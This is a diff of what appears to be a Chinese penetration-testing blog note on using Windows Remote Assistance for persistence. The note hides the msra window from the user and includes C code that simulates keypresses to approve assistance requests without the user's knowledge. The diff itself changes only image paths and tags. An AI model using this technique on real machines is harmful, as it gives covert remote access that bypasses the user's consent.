@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="内网渗透,域渗透,域渗透," />
+    <meta name="keywords" content="内网渗透,权限维持," />
   
 
   <script>
@@ -255,28 +255,28 @@
 <h3 id="实现远程协助"><a href="#实现远程协助" class="headerlink" title="实现远程协助"></a>实现远程协助</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">win7 ：被协助端（服务的）</span><br><span class="line">win11：（客户端）</span><br></pre></td></tr></table></figure>
 
 <h4 id="正常情况下通过windows页面开启远程协助"><a href="#正常情况下通过windows页面开启远程协助" class="headerlink" title="正常情况下通过windows页面开启远程协助"></a>正常情况下通过windows页面开启远程协助</h4><p>1、开启允许远程协助，另外还需要该远程协助能够通过防火墙</p>
-<p><img src="/images/notes/084/image-20220730192233000.png" alt="image-20220730192233000"></p>
+<p><img src="/images/notes/082/image-20220730192233000.png" alt="image-20220730192233000"></p>
 <p>2、导出远程协助文件</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">cmd输入：msra   #设置远程协助</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/084/image-20220730192233001.jpg" alt="image-20220730192233001"></p>
+<p><img src="/images/notes/082/image-20220730192233001.jpg" alt="image-20220730192233001"></p>
 <p>选择将文件另存为，生成.<code>msrcincident 后缀的文件。</code></p>
-<p><img src="/images/notes/084/image-20220730192233002.jpg" alt="image-20220730192233002"></p>
-<p><img src="/images/notes/084/image-20220730192233003.jpg" alt="image-20220730192233003"></p>
+<p><img src="/images/notes/082/image-20220730192233002.jpg" alt="image-20220730192233002"></p>
+<p><img src="/images/notes/082/image-20220730192233003.jpg" alt="image-20220730192233003"></p>
 <p>生成.<code>msrcincident 后缀的文件后，会弹出一个远程协助的会话框，并生成随机的远程协助连接密码</code></p>
-<p><img src="/images/notes/084/image-20220730192233004.jpg" alt="image-20220730192233004"></p>
+<p><img src="/images/notes/082/image-20220730192233004.jpg" alt="image-20220730192233004"></p>
 <p>3、复制生成.<code>msrcincident 后缀</code>的文件到客户端中进行连接</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">客户端执行协助：msra</span><br></pre></td></tr></table></figure>
 
 <p>选择帮助协助他人</p>
-<p><img src="/images/notes/084/image-20220730192233005.png" alt="image-20220730192233005"></p>
+<p><img src="/images/notes/082/image-20220730192233005.png" alt="image-20220730192233005"></p>
 <p>使用邀请文件，也就是生成的.<code>msrcincident 后缀文件</code></p>
-<p><img src="/images/notes/084/image-20220730192233006.png" alt="image-20220730192233006"></p>
+<p><img src="/images/notes/082/image-20220730192233006.png" alt="image-20220730192233006"></p>
 <p>输入协助密码</p>
-<p><img src="/images/notes/084/image-20220730192233007.png" alt="image-20220730192233007"></p>
+<p><img src="/images/notes/082/image-20220730192233007.png" alt="image-20220730192233007"></p>
 <p>输入密码之后需要服务端允许查看内容，才可以协助成功</p>
-<p><img src="/images/notes/084/image-20220730192233008.jpg" alt="image-20220730192233008"></p>
-<p><img src="/images/notes/084/image-20220730192233009.jpg" alt="image-20220730192233009"></p>
+<p><img src="/images/notes/082/image-20220730192233008.jpg" alt="image-20220730192233008"></p>
+<p><img src="/images/notes/082/image-20220730192233009.jpg" alt="image-20220730192233009"></p>
 <h4 id="命令行方式下使用远程协助"><a href="#命令行方式下使用远程协助" class="headerlink" title="命令行方式下使用远程协助"></a>命令行方式下使用远程协助</h4><p>客户端：<br>在正常情况下的远程协助每次生成的远程协助密码是不一样的，而且连接的时候也需要服务端允许协助才可以成功。</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">命令行远程协助的前提条件是：拥有system权限</span><br></pre></td></tr></table></figure>
 
@@ -294,14 +294,14 @@
 
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">msrahinden.exe </span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/084/image-20220730192233010.jpg" alt="image-20220730192233010"></p>
+<p><img src="/images/notes/082/image-20220730192233010.jpg" alt="image-20220730192233010"></p>
 <p>以下代码是当我们客户端远程协助服务端时，需要服务端需要点击“是” 允许协助。模拟点击</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br></pre></td><td class="code"><pre><span class="line">#include &lt;windows.h&gt;</span><br><span class="line">int main()</span><br><span class="line">&#123;</span><br><span class="line">	char *Title = NULL;</span><br><span class="line">	LANGID lid = GetSystemDefaultLangID();</span><br><span class="line">	printf(&quot;[*]LanguageID:0x%04x\n&quot;,lid);</span><br><span class="line">	switch (lid)</span><br><span class="line">	&#123;</span><br><span class="line">		case 0X0804:</span><br><span class="line">			printf(&quot;[*]Language:Chinese\n&quot;,lid);</span><br><span class="line">			Title = &quot;Windows 远程协助&quot;;</span><br><span class="line">			break;</span><br><span class="line">		case 0x0409:</span><br><span class="line">			printf(&quot;[*]Language:Englisth\n&quot;,lid);</span><br><span class="line">			Title = &quot;Windows Remote Assistance&quot;;</span><br><span class="line">			break;</span><br><span class="line">	&#125;</span><br><span class="line">	HWND hwnd = FindWindow(NULL, Title);</span><br><span class="line">	SetActiveWindow(hwnd);</span><br><span class="line">	SetForegroundWindow(hwnd);</span><br><span class="line">	SetFocus(hwnd);</span><br><span class="line">	keybd_event(37,0,0,0);</span><br><span class="line">	keybd_event(37,0,KEYEVENTF_KEYUP,0);</span><br><span class="line">	keybd_event(13,0,0,0);</span><br><span class="line">	keybd_event(13,0,KEYEVENTF_KEYUP,0);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
 
 <p>由于在上一步已经把msra远程协助窗口进行了隐藏，客户端申请远程协助的时候，服务器是看不到弹出来的是否允许协助窗口，最后执行msra_allow.exe 模拟用户点击允许远程协助<br>如果想要实现控制，申请控制的时候也是执行msra_allow.exe模拟点击即可</p>
-<p><img src="/images/notes/084/image-20220730192233011.png" alt="image-20220730192233011"></p>
+<p><img src="/images/notes/082/image-20220730192233011.png" alt="image-20220730192233011"></p>
 <p>效果如下，在实际测试中（我的win11 远程协助win7，在请求进行共享win7的计算机控制时，会出现即使允许了控制但是还是会获取不了控制，只能共享屏幕）</p>
-<p><img src="/images/notes/084/image-20220730192233012.png" alt="image-20220730192233012"></p>
+<p><img src="/images/notes/082/image-20220730192233012.png" alt="image-20220730192233012"></p>
 
     </div>
   </div>
@@ -342,8 +342,8 @@
           <i class="iconfont icon-06tags"></i>标签: 
           
           <span class="span--tag">
-            <a href="/tags/%E5%9F%9F%E6%B8%97%E9%80%8F/">
-              #域渗透
+            <a href="/tags/%E6%9D%83%E9%99%90%E7%BB%B4%E6%8C%81/">
+              #权限维持
             </a>
           </span>
           
